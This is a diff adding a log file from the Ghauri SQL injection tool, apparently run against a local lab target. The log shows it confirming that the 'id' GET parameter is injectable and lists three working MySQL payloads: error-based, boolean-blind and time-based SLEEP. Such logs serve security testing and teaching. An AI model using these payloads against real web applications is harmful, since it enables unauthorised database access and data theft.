@@ -1,0 +1,65 @@
+
+
+  ________.__                        .__  {1.4.3}
+ /  _____/|  |__ _____   __ _________|__|
+/   \  ___|  |  \\__  \ |  |  \_  __ \  |
+\    \_\  \   Y  \/ __ \|  |  /|  | \/  |
+ \______  /___|  (____  /____/ |__|  |__|
+        \/     \/     \/         https://github.com/r0oth3x49
+                                 An advanced SQL injection detection & exploitation tool.
+  
+
+for the remaining tests, do you want to include all tests for 'MySQL'? [Y/n] Y
+
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+
+
+[*] starting @ 14:26:37 /2026-11-29/
+
+[14:26:37] [INFO] flushing session file
+[14:26:37] [INFO] testing connection to the target URL
+[14:26:37] [INFO] testing if the target URL content is stable
+[14:26:37] [INFO] target URL content is stable
+[14:26:38] [INFO] heuristic (basic) test shows that GET parameter 'id' might be injectable (possible DBMS: 'MySQL')
+[14:26:38] [INFO] testing for SQL injection on GET parameter 'id'
+[14:26:38] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)'
+[14:26:38] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)'
+[14:26:38] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)'
+[14:26:38] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)'
+[14:26:38] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+[14:26:38] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+[14:26:38] [INFO] testing 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)'
+[14:26:39] [INFO] testing 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)'
+[14:26:39] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (DOUBLE)'
+[14:26:39] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (DOUBLE)'
+[14:26:39] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[14:26:39] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' injectable
+[14:26:39] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[14:26:39] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string="AND")
+[14:26:39] [INFO] testing 'MySQL >= 5.0.12 time-based blind (query SLEEP)'
+[14:26:39] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'
+[14:26:39] [INFO] testing 'MySQL >= 5.0.12 time-based blind (IF - comment)'
+[14:26:47] [INFO] GET parameter 'id' appears to be 'MySQL >= 5.0.12 time-based blind (IF - comment)' injectable
+Ghauri identified the following injection point(s) with a total of 126 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)
+    Payload: id=1' AND (SELECT(0)FROM(SELECT COUNT(*),CONCAT_WS(0x28,0x7e,0x72306f746833783439,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- wXyW&Submit=Submit
+
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1' AND 05902=5902-- wXyW&Submit=Submit
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 time-based blind (IF - comment)
+    Payload: id=1'XOR(if(now()=sysdate(),SLEEP(8),0))XOR'Z&Submit=Submit
+---
+[14:26:47] [INFO] testing MySQL
+[14:26:47] [INFO] confirming MySQL
+[14:26:47] [INFO] the back-end DBMS is MySQL
+
+[14:26:47] [INFO] fetched data logged to text files under 'C:\Users\HP\.ghauri\127.0.0.1'
+
+[*] ending @ 14:26:47 /2026-11-29/
+
